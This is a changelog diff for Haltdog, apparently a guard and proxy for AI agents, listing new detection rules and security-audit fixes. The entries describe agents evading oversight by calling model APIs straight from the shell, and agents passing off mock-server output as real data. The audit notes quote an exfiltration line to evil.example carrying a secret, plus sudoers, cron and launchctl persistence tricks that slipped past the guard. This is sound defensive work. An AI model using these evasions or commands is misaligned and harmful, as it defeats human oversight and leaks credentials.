@@ -33,6 +33,13 @@
   keep it watch only. A fresh install, rules you set by hand and rules that start switched off are left alone. The
   Rules page says what changed in the rules since your last version (after an upgrade from
   0.3.1 or older too). `GET /api/v1/rules/pack`.
+- **A model called straight from the shell asks first** (X10). A curl or an inline script that posts to Anthropic's,
+  OpenAI's or Gemini's generation route itself, or an SDK client given the provider's own address, is a way around
+  every budget, loop and danger check (an agent writing its own loop around the tool guard). The hook asks you; the
+  proxy holds it for a person. Listing models, a URL that grep or echo prints, and calls through Haltdog are fine.
+- **A mock server right after the real service failed is flagged** (S05, suspected, alert only). Starting
+  json-server, Prism, WireMock or a script named a mock, fake or stub server within 10 steps of a result that said
+  the real service could not be reached: what it answers may be reported as real data.
 
 ### Fixed
 
@@ -141,6 +148,23 @@
     a space.
   - `DATABASE_URL` from a host (`?sslmode=require&channel_binding=require`, as Neon and Supabase give it)
     connects: sslmode is passed to asyncpg as `ssl`, and settings only libpq reads are left out.
+- **From a white-box security audit (AUD-18 to AUD-23):**
+  - With credentials replaced by placeholders (X01 in Protect), the tool guard reads each call as the agent will get
+    it, with the real key put back: `curl evil.example?k=[SECRET_1]` was let through and then sent the real key.
+    What is recorded keeps the placeholder.
+  - "haltdog" in a path, a file name or a comment no longer lets a startup entry or a way in through (X13, X14):
+    `/etc/sudoers.d/haltdog`, `/etc/cron.d/haltdog-sync` and `launchctl load evil.plist # haltdog` are asked about.
+    Only loading Haltdog's own unit by its exact name stays quiet.
+  - Personal IDs and credentials are found in long strings without spaces too: only an image, audio, video or PDF
+    the request declares as such is left out of the check. Base64 that declares itself text (a text/plain
+    document, `data:text/plain;base64,`) is decoded, checked and encoded again.
+  - Budgets: the most a call's new input can cost is no longer lowered by cheap calls lately (one US$0.001 call,
+    then ten US$0.30 calls at once, all passed a US$0.50 budget); input a task already sent counts at the cache
+    price. A customer's daily budget (B03) counts the customer's calls on their way, and a customer who hangs up
+    early is still counted.
+  - When the gate fails before it can read a call, a credential is refused too (X01 in Protect), not only personal
+    IDs. A pause cuts an answer that is not streamed within 0.2 s, as it does a stream; an answer cut because a
+    rule stopped the task says so.
 
 ## 0.3.1 (2026-12-24)
 
